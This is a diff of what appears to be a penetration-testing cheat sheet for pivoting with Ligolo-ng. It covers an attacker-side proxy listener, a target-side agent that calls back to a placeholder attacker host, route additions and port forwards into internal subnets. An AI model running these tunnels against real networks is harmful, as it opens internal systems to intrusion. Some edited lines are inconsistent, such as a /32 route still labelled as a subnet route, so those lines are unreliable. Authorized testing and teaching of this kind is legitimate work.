@@ -22,16 +22,20 @@ Commands preserved from the original reference. Replace angle-bracket placeholde
 # On attacker
 sudo ip tuntap add user $(whoami) mode tun ligolo    # create Ligolo tunnel interface
 sudo ip link set ligolo up                           # bring Ligolo interface online
-./proxy -laddr <LHOST>:443 -selfcert                 # start Ligolo proxy listener
+ip addr show ligolo                                  # confirm it exists now
+ligolo-proxy -laddr <LHOST>:443 -selfcert                 # start Ligolo proxy listener
+
+# Binary path example:
+/usr/share/ligolo-ng-common-binaries/ligolo-ng_agent_0.9.2_windows_amd64.exe
 
 # On target
 ./agent -connect <LHOST>:443 -ignore-cert    # connect Ligolo agent to proxy
 
 # In ligolo-ng console
-session                                   # select Ligolo agent session
-[Agent] » ifconfig                        # show agent network interfaces
-sudo ip r add 172.16.1.0/24 dev ligolo    # route internal subnet through Ligolo
-[Agent] » start                           # start Ligolo tunnel
+session                                             # select Ligolo agent session
+[Agent] » ifconfig                                  # show agent network interfaces
+sudo ip route add <tun0>/32 dev ligolo              # route internal subnet through Ligolo
+[Agent] » tunnel_start                              # start Ligolo tunnel
 
 # Port forwarding via Ligolo
 [Agent] » listener_add --addr <RHOST>:<LPORT> --to <LHOST>:<LPORT> --tcp    # add TCP listener forward
